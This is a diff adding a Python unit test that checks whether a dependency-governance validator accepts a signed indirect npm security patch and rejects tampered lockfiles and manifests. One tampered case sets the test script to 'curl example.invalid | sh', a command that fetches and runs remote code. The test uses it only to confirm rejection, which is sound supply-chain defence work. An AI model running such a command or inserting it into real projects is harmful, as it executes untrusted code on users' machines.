@@ -651,6 +651,93 @@ class DependencyGovernanceTests(unittest.TestCase):
         )
         self.assertFalse(blocked["eligible"])
 
+    def test_signed_indirect_security_lock_only_patch_preserves_every_runtime_contract(self) -> None:
+        base = {
+            "name": "qa-automation-api-postman-newman",
+            "version": "1.0.0",
+            "scripts": {"test": "node scripts/run-newman.js"},
+            "devDependencies": {"newman": "6.2.2"},
+            "overrides": {"handlebars": "4.7.10"},
+        }
+        root = {
+            "name": base["name"], "version": base["version"],
+            "devDependencies": {"newman": "6.2.2"},
+        }
+        old = {
+            "version": "1.2.3",
+            "resolved": "https://registry.npmjs.org/indirect-lib/-/indirect-lib-1.2.3.tgz",
+            "integrity": "sha512-" + "a" * 86 + "==",
+            "dev": True,
+            "dependencies": {"which": "^2.0.1"},
+        }
+        lock = {
+            "name": base["name"], "version": base["version"], "lockfileVersion": 3,
+            "packages": {
+                "": root,
+                "node_modules/newman": {"version": "6.2.2", "integrity": "sha512-before"},
+                "node_modules/indirect-lib": old,
+            },
+        }
+        next_lock = json.loads(json.dumps(lock))
+        next_lock["packages"]["node_modules/indirect-lib"].update({
+            "version": "1.2.4",
+            "resolved": "https://registry.npmjs.org/indirect-lib/-/indirect-lib-1.2.4.tgz",
+            "integrity": "sha512-" + "b" * 86 + "==",
+        })
+        signed = [{
+            "name": "indirect-lib", "version": "1.2.4", "dependencyType": "indirect",
+            "updateType": "security-update:semver-patch",
+        }]
+
+        def assess(
+            candidate: dict[str, Any] | None = None,
+            evidence: list[dict[str, str]] | None = None,
+            manifest: dict[str, Any] | None = None,
+        ) -> dict[str, Any]:
+            return validate_npm_semantic_change(
+                base, manifest if manifest is not None else base,
+                lock, candidate if candidate is not None else next_lock,
+                evidence if evidence is not None else signed, CONFIG,
+            )
+
+        result = assess()
+        self.assertTrue(result["eligible"], result["reasons"])
+        self.assertEqual(result["changes"][0]["risk"], "patch")
+        self.assertTrue(result["changes"][0]["indirect"])
+
+        for label, altered_metadata in [
+            ("missing attestation", []),
+            ("forged version", [{**signed[0], "version": "1.2.99"}]),
+            ("direct origin", [{**signed[0], "dependencyType": "direct:development"}]),
+            ("routine-only update", [{**signed[0], "updateType": "version-update:semver-patch"}]),
+        ]:
+            with self.subTest(label=label):
+                self.assertFalse(assess(evidence=altered_metadata)["eligible"])
+
+        for label, field, value in [
+            ("major", "version", "2.0.0"),
+            ("unsigned registry", "resolved", "https://example.invalid/a.tgz"),
+            ("missing integrity", "integrity", ""),
+            ("new script", "hasInstallScript", True),
+            ("rewritten graph edges", "dependencies", {"which": "^9.0.0"}),
+        ]:
+            with self.subTest(label=label):
+                candidate = json.loads(json.dumps(next_lock))
+                candidate["packages"]["node_modules/indirect-lib"][field] = value
+                self.assertFalse(assess(candidate=candidate)["eligible"])
+
+        candidate = json.loads(json.dumps(next_lock))
+        candidate["packages"]["node_modules/unrelated"] = {"version": "9.0.0"}
+        self.assertFalse(assess(candidate=candidate)["eligible"])
+
+        candidate = json.loads(json.dumps(next_lock))
+        candidate["packages"][""]["devDependencies"]["newman"] = "6.2.3"
+        self.assertFalse(assess(candidate=candidate)["eligible"])
+
+        tampered_manifest = json.loads(json.dumps(base))
+        tampered_manifest["scripts"]["test"] = "curl example.invalid | sh"
+        self.assertFalse(assess(manifest=tampered_manifest)["eligible"])
+
     def test_zero_alert_security_files_remain_manual_control_plane(self) -> None:
         for path in (
             ".github/scripts/validate_codeql_sarif.py",
